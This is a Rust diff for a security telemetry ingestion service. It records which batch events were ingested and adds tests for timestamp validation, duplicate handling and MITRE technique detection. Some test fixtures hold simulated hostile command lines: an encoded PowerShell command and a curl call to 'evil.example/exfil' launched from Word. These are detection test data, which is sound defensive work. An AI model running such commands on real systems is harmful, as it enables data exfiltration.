@@ -193,15 +193,20 @@ impl TelemetryRepository for InMemoryTelemetryStore {
                     processed_events: 0,
                     duplicate_events: 0,
                     total_events: events.len(),
+                    ingested_indices: Vec::new(),
                 });
             }
         }
 
         let mut processed = 0usize;
         let mut duplicates = 0usize;
-        for ev in events {
+        let mut ingested_indices = Vec::new();
+        for (idx, ev) in events.iter().enumerate() {
             match self.ingest_single(ev).await? {
-                SingleIngestOutcome::Ingested => processed += 1,
+                SingleIngestOutcome::Ingested => {
+                    processed += 1;
+                    ingested_indices.push(idx);
+                }
                 SingleIngestOutcome::DuplicateIgnored => duplicates += 1,
             }
         }
@@ -215,6 +220,7 @@ impl TelemetryRepository for InMemoryTelemetryStore {
             processed_events: processed,
             duplicate_events: duplicates,
             total_events: events.len(),
+            ingested_indices,
         })
     }
 }
@@ -1377,6 +1383,275 @@ async fn native_cyberdna_toggle_defaults_false_and_runs_full_native_pipeline() {
         assert_eq!(summaries[0].risk_score, 50);
         assert_eq!(summaries[0].severity, "High");
         assert_eq!(summaries[0].triage_level, "MEDIUM");
+    }
+
+    drop(app);
+    supervisor.shutdown().await;
+}
+
+#[tokio::test]
+async fn malformed_event_timestamp_returns_bad_request() {
+    let store = Arc::new(InMemoryTelemetryStore::default());
+    seed_device(&store, "DEV-TS", DeviceTrustStatus::Authorized, "st-tok-ts");
+    let settings = Settings::from_map(&HashMap::new()).unwrap();
+    let (app, supervisor) = build_ingestion_app(store, settings);
+
+    let resp = app
+        .clone()
+        .oneshot(
+            Request::builder()
+                .method("POST")
+                .uri("/api/events")
+                .header("content-type", "application/json")
+                .header("x-device-id", "DEV-TS")
+                .header("x-sensor-token", "st-tok-ts")
+                .body(Body::from(
+                    json!({
+                        "event_id": 4688,
+                        "record_id": 10,
+                        "channel": "Security",
+                        "timestamp": "not-a-valid-timestamp"
+                    })
+                    .to_string(),
+                ))
+                .unwrap(),
+        )
+        .await
+        .unwrap();
+    assert_eq!(resp.status(), StatusCode::BAD_REQUEST);
+    drop(app);
+    supervisor.shutdown().await;
+}
+
+#[tokio::test]
+async fn partial_duplicate_batch_evaluates_only_newly_ingested_events() {
+    let store = Arc::new(InMemoryTelemetryStore::default());
+    seed_device(&store, "DEV-PDUP", DeviceTrustStatus::Authorized, "st-tok-pdup");
+
+    let mut vars = HashMap::new();
+    vars.insert("INGEST_ENABLE_ANALYTICS_BRIDGE".to_string(), "true".to_string());
+    vars.insert("INGEST_USE_NATIVE_MITRE".to_string(), "true".to_string());
+    let settings = Settings::from_map(&vars).unwrap();
+
+    let repo_root = std::path::PathBuf::from(env!("CARGO_MANIFEST_DIR"))
+        .parent()
+        .unwrap()
+        .parent()
+        .unwrap()
+        .to_path_buf();
+    let bridge_pool = sentineltwin_analytics_bridge::AnalyticsBridgePool::new_with_timeout(
+        repo_root,
+        settings.ingestion.pyo3_max_concurrent_calls,
+        std::time::Duration::from_millis(settings.ingestion.pyo3_call_timeout_ms),
+    )
+    .unwrap();
+
+    let observed: Arc<Mutex<Vec<EvaluationSummary>>> = Arc::new(Mutex::new(Vec::new()));
+    let observed_clone = observed.clone();
+    let observer: sentineltwin_ingestion::EvaluationObserver = Arc::new(move |summary| {
+        observed_clone.lock().unwrap().push(summary.clone());
+    });
+
+    let (queue, supervisor) = IngestionQueue::start_with_evaluator(
+        settings.ingestion,
+        store.clone(),
+        store.clone(),
+        Arc::new(PyO3IntelligenceEvaluator::with_all_native_options(
+            bridge_pool,
+            true,
+            false,
+            false,
+            false,
+        )),
+        Some(observer),
+    );
+    let state = Arc::new(AppState::with_ingestion(
+        settings,
+        Arc::new(MockReady),
+        store.clone(),
+        store.clone(),
+        store.clone(),
+        store.clone(),
+        queue,
+    ));
+    let app = build_router(state);
+
+    // First, ingest record_id 501 individually
+    let r1 = app
+        .clone()
+        .oneshot(
+            Request::builder()
+                .method("POST")
+                .uri("/api/events")
+                .header("content-type", "application/json")
+                .header("x-device-id", "DEV-PDUP")
+                .header("x-sensor-token", "st-tok-pdup")
+                .body(Body::from(
+                    json!({
+                        "event_id": 4688,
+                        "record_id": 501,
+                        "channel": "Security",
+                        "process_name": "whoami.exe",
+                        "command_line": "whoami"
+                    })
+                    .to_string(),
+                ))
+                .unwrap(),
+        )
+        .await
+        .unwrap();
+    assert_eq!(r1.status(), StatusCode::CREATED);
+    assert_eq!(observed.lock().unwrap().len(), 1);
+    observed.lock().unwrap().clear();
+
+    // Now send a batch containing record_id 501 (duplicate) and record_id 502 (new)
+    let r2 = app
+        .clone()
+        .oneshot(
+            Request::builder()
+                .method("POST")
+                .uri("/api/events/batch")
+                .header("content-type", "application/json")
+                .header("x-device-id", "DEV-PDUP")
+                .header("x-sensor-token", "st-tok-pdup")
+                .body(Body::from(
+                    json!({
+                        "batch_id": "batch-partial-dup",
+                        "device_id": "DEV-PDUP",
+                        "transport": "DIRECT",
+                        "events": [
+                            {
+                                "event_id": 4688,
+                                "record_id": 501,
+                                "channel": "Security",
+                                "device_id": "DEV-PDUP",
+                                "process_name": "whoami.exe",
+                                "command_line": "whoami"
+                            },
+                            {
+                                "event_id": 4688,
+                                "record_id": 502,
+                                "channel": "Security",
+                                "device_id": "DEV-PDUP",
+                                "process_name": "powershell.exe",
+                                "command_line": "powershell.exe -EncodedCommand SQBFAFgA"
+                            }
+                        ]
+                    })
+                    .to_string(),
+                ))
+                .unwrap(),
+        )
+        .await
+        .unwrap();
+    assert_eq!(r2.status(), StatusCode::CREATED);
+    let body_bytes = r2.into_body().collect().await.unwrap().to_bytes();
+    let body_json: Value = serde_json::from_slice(&body_bytes).unwrap();
+    assert_eq!(body_json["processed_events"], 1);
+    assert_eq!(body_json["duplicate_events"], 1);
+
+    {
+        let summaries = observed.lock().unwrap();
+        assert_eq!(
+            summaries.len(),
+            1,
+            "only the newly ingested event (502) should be evaluated"
+        );
+        assert_eq!(summaries[0].mitre_technique_id.as_deref(), Some("T1059.001"));
+    }
+
+    drop(app);
+    supervisor.shutdown().await;
+}
+
+#[tokio::test]
+async fn evaluator_forwards_parent_process_from_raw_payload() {
+    let store = Arc::new(InMemoryTelemetryStore::default());
+    seed_device(&store, "DEV-PAR", DeviceTrustStatus::Authorized, "st-tok-par");
+
+    let mut vars = HashMap::new();
+    vars.insert("INGEST_ENABLE_ANALYTICS_BRIDGE".to_string(), "true".to_string());
+    vars.insert("INGEST_USE_NATIVE_MITRE".to_string(), "true".to_string());
+    let settings = Settings::from_map(&vars).unwrap();
+
+    let repo_root = std::path::PathBuf::from(env!("CARGO_MANIFEST_DIR"))
+        .parent()
+        .unwrap()
+        .parent()
+        .unwrap()
+        .to_path_buf();
+    let bridge_pool = sentineltwin_analytics_bridge::AnalyticsBridgePool::new_with_timeout(
+        repo_root,
+        settings.ingestion.pyo3_max_concurrent_calls,
+        std::time::Duration::from_millis(settings.ingestion.pyo3_call_timeout_ms),
+    )
+    .unwrap();
+
+    let observed: Arc<Mutex<Vec<EvaluationSummary>>> = Arc::new(Mutex::new(Vec::new()));
+    let observed_clone = observed.clone();
+    let observer: sentineltwin_ingestion::EvaluationObserver = Arc::new(move |summary| {
+        observed_clone.lock().unwrap().push(summary.clone());
+    });
+
+    let (queue, supervisor) = IngestionQueue::start_with_evaluator(
+        settings.ingestion,
+        store.clone(),
+        store.clone(),
+        Arc::new(PyO3IntelligenceEvaluator::with_all_native_options(
+            bridge_pool,
+            true,
+            false,
+            false,
+            false,
+        )),
+        Some(observer),
+    );
+    let state = Arc::new(AppState::with_ingestion(
+        settings,
+        Arc::new(MockReady),
+        store.clone(),
+        store.clone(),
+        store.clone(),
+        store.clone(),
+        queue,
+    ));
+    let app = build_router(state);
+
+    let r = app
+        .clone()
+        .oneshot(
+            Request::builder()
+                .method("POST")
+                .uri("/api/events")
+                .header("content-type", "application/json")
+                .header("x-device-id", "DEV-PAR")
+                .header("x-sensor-token", "st-tok-par")
+                .body(Body::from(
+                    json!({
+                        "event_id": 4688,
+                        "record_id": 701,
+                        "channel": "Security",
+                        "device_id": "DEV-PAR",
+                        "process_name": "curl.exe",
+                        "parent_process": "winword.exe",
+                        "command_line": "curl.exe http://evil.example/exfil",
+                        "details": {
+                            "bytes_sent": 10000000,
+                            "destination_port": 4444
+                        }
+                    })
+                    .to_string(),
+                ))
+                .unwrap(),
+        )
+        .await
+        .unwrap();
+    assert_eq!(r.status(), StatusCode::CREATED);
+
+    {
+        let summaries = observed.lock().unwrap();
+        assert_eq!(summaries.len(), 1);
+        assert_eq!(summaries[0].mitre_technique_id.as_deref(), Some("T1041"));
     }
 
     drop(app);
